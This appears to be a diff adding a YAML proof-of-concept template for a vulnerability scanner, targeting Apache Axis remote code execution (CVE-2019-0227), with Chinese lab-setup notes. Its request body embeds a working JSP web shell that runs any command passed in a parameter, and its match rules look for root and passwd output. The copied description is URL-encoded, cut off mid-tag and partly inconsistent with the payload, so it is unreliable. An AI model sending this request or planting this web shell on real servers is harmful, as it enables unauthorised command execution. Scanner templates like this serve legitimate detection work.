@@ -1,0 +1,133 @@
+Id:
+VulnIde: 'vuln-Tss-6135'
+Name: 'Apache Axis 远程代码执行漏洞 CVE-2019-0227'
+CVEId: 'CVE-2019-0227'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/axis/services/RandomService'
+    Headers: |-
+      Content-Type: text/xml;charset=UTF-8
+      SOAPAction: ""
+      User-Agent: Apache-HttpClient/4.1.1 (java 1.5)
+    PostData: |-
+      <?xml version="1.0" encoding="utf-8"?>
+      <soapenv:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"
+      xmlns:api="http://127.0.0.1/Integrics/Enswitch/API"
+      xmlns:xsd="http://www.w3.org/2001/XMLSchema"
+      xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/">
+      <soapenv:Body>
+      <api:main
+      soapenv:encodingStyle="http://schemas.xmlsoap.org/soap/encoding/">
+      <api:in0><![CDATA[
+      <%@page import="java.util.*,java.io.*"%><% if (request.getParameter("c") != null) { Process p = Runtime.getRuntime().exec(request.getParameter("c")); DataInputStream dis = new DataInputStream(p.getInputStream()); String disr = dis.readLine(); while ( disr != null ) { out.println(disr); disr = dis.readLine(); }; p.destroy(); }%>
+      ]]>
+      </api:in0>
+      </api:main>
+      </soapenv:Body>
+      </soapenv:Envelope>
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache Axis 远程代码执行漏洞 CVE-2019-0227
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EApache Axis 远程代码执行漏洞%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3EApache Axis 服务被用于部署各种接口服务。其中，AdminService 接口允许管理员远程访问管理服务，相关配置在 /axis/WEB-INF/server-config.wsdd(部署应用后产生)，其中enableRemoteAdmin默认为false，只允许本地管理。%3C/p%3E
+  %3Cp%3E若将enableRemoteAdmin设置为true，则可以执行 JNDI 注入，执行任意代码或反弹 Shell。%3C/p%3E
+  %3Ch2%3E环境搭建%3C/h2%3E
+  %3Cp%3E下载 %3Ca href="http://mirror.navercorp.com/apache/axis/axis/java/1.4/axis-bin-1_4.tar.gz"%3Eaxis bin%3C/a%3E 解压，将 webapps 下 axis 文件夹复制到 tomcat 环境下 webapps 目录下。%3C/p%3E
+  %3Cp%3E修改环境变量：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Evim ~/.profile
+  %3C/pre%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eexport AXIS_HOME=/usr/tomcat/apache-tomcat-8.5.90/webapps/axis
+  export AXIS_LIB=$AXIS_HOME/WEB-INF/lib
+  export AXISCLASSPATH=$AXIS_LIB/axis.jar:$AXIS_LIB/commons-discovery-0.2.jar:$AXIS_LIB/commons-logging-1.0.4.jar:$AXIS_LIB/jaxrpc.jar:$AXIS_LIB/saaj.jar:$AXIS_LIB/log4j-1.2.8.jar:$AXIS_LIB/xml-apis.jar:$AXIS_LIB/xercesImpl.jar:$AXIS_LIB/wsdl4j-1.5.1.jar
+  %3C/pre%3E
+  %3Cp%3E刷新环境变量：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Esource ~/.profile
+  %3C/pre%3E
+  %3Cp%3E开启RemoteAdmin服务：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Evim webapps/axis/WEB-INF/deploy.wsdd
+  %3C/pre%3
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-11709）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111709
+  http://mirror.navercorp.com/apache/axis/axis/java/1.4/axis-bin-1_4.tar.gz
+  http://xml.apache.org/axis/wsdd/
+  http://xml.apache.org/axis/wsdd/providers/java
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache Axis 远程代码执行漏洞 CVE-2019-0227
+    Description: |
+      【语料描述】Apache Axis 远程代码执行漏洞 CVE-2019-0227
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EApache Axis 远程代码执行漏洞%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3EApache Axis 服务被用于部署各种接口服务。其中，AdminService 接口允许管理员远程访问管理服务，相关配置在 /axis/WEB-INF/server-config.wsdd(部署应用后产生)，其中enableRemoteAdmin默认为false，只允许本地管理。%3C/p%3E
+      %3Cp%3E若将enableRemoteAdmin设置为true，则可以执行 JNDI 注入，执行任意代码或反弹 Shell。%3C/p%3E
+      %3Ch2%3E环境搭建%3C/h2%3E
+      %3Cp%3E下载 %3Ca href="http://mirror.navercorp.com/apache/axis/axis/java/1.4/axis-bin-1_4.tar.gz"%3Eaxis bin%3C/a%3E 解压，将 webapps 下 axis 文件夹复制到 tomcat 环境下 webapps 目录下。%3C/p%3E
+      %3Cp%3E修改环境变量：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Evim ~/.profile
+      %3C/pre%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eexport AXIS_HOME=/usr/tomcat/apache-tomcat-8.5.90/webapps/axis
+      export AXIS_LIB=$AXIS_HOME/WEB-INF/lib
+      export AXISCLASSPATH=$AXIS_LIB/axis.jar:$AXIS_LIB/commons-discovery-0.2.jar:$AXIS_LIB/commons-logging-1.0.4.jar:$AXIS_LIB/jaxrpc.jar:$AXIS_LIB/saaj.jar:$AXIS_LIB/log4j-1.2.8.jar:$AXIS_LIB/xml-apis.jar:$AXIS_LIB/xercesImpl.jar:$AXIS_LIB/wsdl4j-1.5.1.jar
+      %3C/pre%3E
+      %3Cp%3E刷新环境变量：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Esource ~/.profile
+      %3C/pre%3E
+      %3Cp%3E开启RemoteAdmin服务：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Evim webapps/axis/WEB-INF/deploy.wsdd
+      %3C/pre%3
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-11709）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-11709)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-11709). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
